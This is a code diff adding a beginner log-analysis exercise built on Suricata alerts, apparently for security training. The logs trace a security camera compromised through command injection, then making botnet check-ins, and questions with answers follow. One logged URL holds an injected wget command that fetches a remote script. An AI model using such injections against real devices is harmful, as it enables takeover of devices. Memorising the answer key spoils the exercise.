@@ -912,5 +912,45 @@ export const SCENARIOS = [
     "why": "It was one name, once. Many services use long names. Sending a file takes a lot of them."
    }
   ]
+ },
+ {
+  "id": "camera",
+  "title": "The camera that called home",
+  "level": "Beginner",
+  "system": "Suricata",
+  "blurb": "A small shop runs Suricata, a free program that watches network traffic. It raised several alerts overnight. Work out which ones matter.",
+  "text": "{\"timestamp\":\"2026-12-23T01:12:04.693003+0000\",\"flow_id\":1207919,\"event_type\":\"dns\",\"src_ip\":\"192.168.1.22\",\"src_port\":50000,\"dest_ip\":\"192.168.1.1\",\"dest_port\":53,\"proto\":\"UDP\",\"dns\":{\"type\":\"query\",\"id\":4100,\"rrname\":\"mail.example.com\",\"rrtype\":\"A\"}}\n{\"timestamp\":\"2026-12-23T01:12:05.986006+0000\",\"flow_id\":1215838,\"event_type\":\"tls\",\"src_ip\":\"192.168.1.22\",\"src_port\":50122,\"dest_ip\":\"192.0.2.80\",\"dest_port\":443,\"proto\":\"TCP\",\"tls\":{\"sni\":\"mail.example.com\",\"version\":\"TLS 1.3\"}}\n{\"timestamp\":\"2026-12-23T01:20:31.279009+0000\",\"flow_id\":1223757,\"event_type\":\"alert\",\"src_ip\":\"192.168.1.22\",\"src_port\":51544,\"dest_ip\":\"192.0.2.30\",\"dest_port\":3478,\"proto\":\"UDP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000011,\"rev\":1,\"signature\":\"INFO Video call setup (STUN)\",\"category\":\"Misc activity\",\"severity\":3}}\n{\"timestamp\":\"2026-12-23T01:41:09.572012+0000\",\"flow_id\":1231676,\"event_type\":\"alert\",\"src_ip\":\"198.51.100.23\",\"src_port\":40113,\"dest_ip\":\"192.168.1.10\",\"dest_port\":443,\"proto\":\"TCP\",\"alert\":{\"action\":\"blocked\",\"gid\":1,\"signature_id\":9000102,\"rev\":1,\"signature\":\"WEB Path traversal in shop login page\",\"category\":\"Web Application Attack\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T01:41:12.865015+0000\",\"flow_id\":1239595,\"event_type\":\"alert\",\"src_ip\":\"198.51.100.23\",\"src_port\":40114,\"dest_ip\":\"192.168.1.10\",\"dest_port\":443,\"proto\":\"TCP\",\"alert\":{\"action\":\"blocked\",\"gid\":1,\"signature_id\":9000102,\"rev\":1,\"signature\":\"WEB Path traversal in shop login page\",\"category\":\"Web Application Attack\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T02:07:44.158018+0000\",\"flow_id\":1247514,\"event_type\":\"alert\",\"src_ip\":\"203.0.113.66\",\"src_port\":42318,\"dest_ip\":\"192.168.1.50\",\"dest_port\":80,\"proto\":\"TCP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000040,\"rev\":1,\"signature\":\"SCAN Many ports tried from one address\",\"category\":\"Detection of a Network Scan\",\"severity\":3}}\n{\"timestamp\":\"2026-12-23T02:08:15.451021+0000\",\"flow_id\":1255433,\"event_type\":\"alert\",\"src_ip\":\"203.0.113.66\",\"src_port\":42377,\"dest_ip\":\"192.168.1.50\",\"dest_port\":80,\"proto\":\"TCP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000207,\"rev\":1,\"signature\":\"EXPLOIT Security camera web page command injection\",\"category\":\"Attempted Administrator Privilege Gain\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T02:08:15.744024+0000\",\"flow_id\":1263352,\"event_type\":\"http\",\"src_ip\":\"203.0.113.66\",\"src_port\":42377,\"dest_ip\":\"192.168.1.50\",\"dest_port\":80,\"proto\":\"TCP\",\"http\":{\"hostname\":\"198.51.100.7\",\"url\":\"/goform/setTime?zone=;wget+http://203.0.113.66/cam.sh\",\"http_user_agent\":\"curl/8.5.0\",\"http_method\":\"GET\",\"protocol\":\"HTTP/1.1\",\"status\":200,\"length\":31}}\n{\"timestamp\":\"2026-12-23T02:08:17.037027+0000\",\"flow_id\":1271271,\"event_type\":\"http\",\"src_ip\":\"192.168.1.50\",\"src_port\":38112,\"dest_ip\":\"203.0.113.66\",\"dest_port\":80,\"proto\":\"TCP\",\"http\":{\"hostname\":\"203.0.113.66\",\"url\":\"/cam.sh\",\"http_user_agent\":\"Wget\",\"http_method\":\"GET\",\"protocol\":\"HTTP/1.1\",\"status\":200,\"length\":2204}}\n{\"timestamp\":\"2026-12-23T02:09:01.330030+0000\",\"flow_id\":1279190,\"event_type\":\"alert\",\"src_ip\":\"192.168.1.50\",\"src_port\":38209,\"dest_ip\":\"198.51.100.140\",\"dest_port\":8443,\"proto\":\"TCP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000311,\"rev\":1,\"signature\":\"MALWARE Known botnet check-in\",\"category\":\"Malware Command and Control Activity Detected\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T02:14:01.623033+0000\",\"flow_id\":1287109,\"event_type\":\"alert\",\"src_ip\":\"192.168.1.50\",\"src_port\":38210,\"dest_ip\":\"198.51.100.140\",\"dest_port\":8443,\"proto\":\"TCP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000311,\"rev\":1,\"signature\":\"MALWARE Known botnet check-in\",\"category\":\"Malware Command and Control Activity Detected\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T02:19:02.916036+0000\",\"flow_id\":1295028,\"event_type\":\"alert\",\"src_ip\":\"192.168.1.50\",\"src_port\":38211,\"dest_ip\":\"198.51.100.140\",\"dest_port\":8443,\"proto\":\"TCP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000311,\"rev\":1,\"signature\":\"MALWARE Known botnet check-in\",\"category\":\"Malware Command and Control Activity Detected\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T02:24:01.209039+0000\",\"flow_id\":1302947,\"event_type\":\"alert\",\"src_ip\":\"192.168.1.50\",\"src_port\":38212,\"dest_ip\":\"198.51.100.140\",\"dest_port\":8443,\"proto\":\"TCP\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":9000311,\"rev\":1,\"signature\":\"MALWARE Known botnet check-in\",\"category\":\"Malware Command and Control Activity Detected\",\"severity\":1}}\n{\"timestamp\":\"2026-12-23T02:30:48.502042+0000\",\"flow_id\":1310866,\"event_type\":\"dns\",\"src_ip\":\"192.168.1.22\",\"src_port\":50403,\"dest_ip\":\"192.168.1.1\",\"dest_port\":53,\"proto\":\"UDP\",\"dns\":{\"type\":\"query\",\"id\":4113,\"rrname\":\"www.example.org\",\"rrtype\":\"A\"}}\n{\"timestamp\":\"2026-12-23T02:31:20.795045+0000\",\"flow_id\":1318785,\"event_type\":\"flow\",\"src_ip\":\"192.168.1.22\",\"src_port\":50980,\"dest_ip\":\"192.0.2.80\",\"dest_port\":443,\"proto\":\"TCP\",\"flow\":{\"pkts_toserver\":18,\"pkts_toclient\":22,\"bytes_toserver\":2410,\"bytes_toclient\":18811,\"state\":\"closed\"}}",
+  "questions": [
+   {
+    "q": "Which computer or device is infected?",
+    "a": "192.168.1.50",
+    "why": "It kept contacting an address that the network monitor knows as a botnet's."
+   },
+   {
+    "q": "What kind of device is it?",
+    "a": "camera",
+    "also": [
+     "security camera",
+     "a security camera",
+     "a camera"
+    ],
+    "why": "The alert at 02:08 names the weakness that was used: a security camera's web page."
+   },
+   {
+    "q": "Which address broke into it?",
+    "a": "203.0.113.66",
+    "why": "It attacked the camera, and two seconds later the camera downloaded a file from it."
+   },
+   {
+    "q": "Which address does the device call now?",
+    "a": "198.51.100.140",
+    "why": "It checks in every five minutes, like a program waiting for orders."
+   },
+   {
+    "q": "198.51.100.23 attacked the shop's web server. Did it get through?",
+    "a": "no",
+    "why": "Both alerts say the traffic was blocked. The camera's alert says \"allowed\"."
+   }
+  ]
  }
 ];
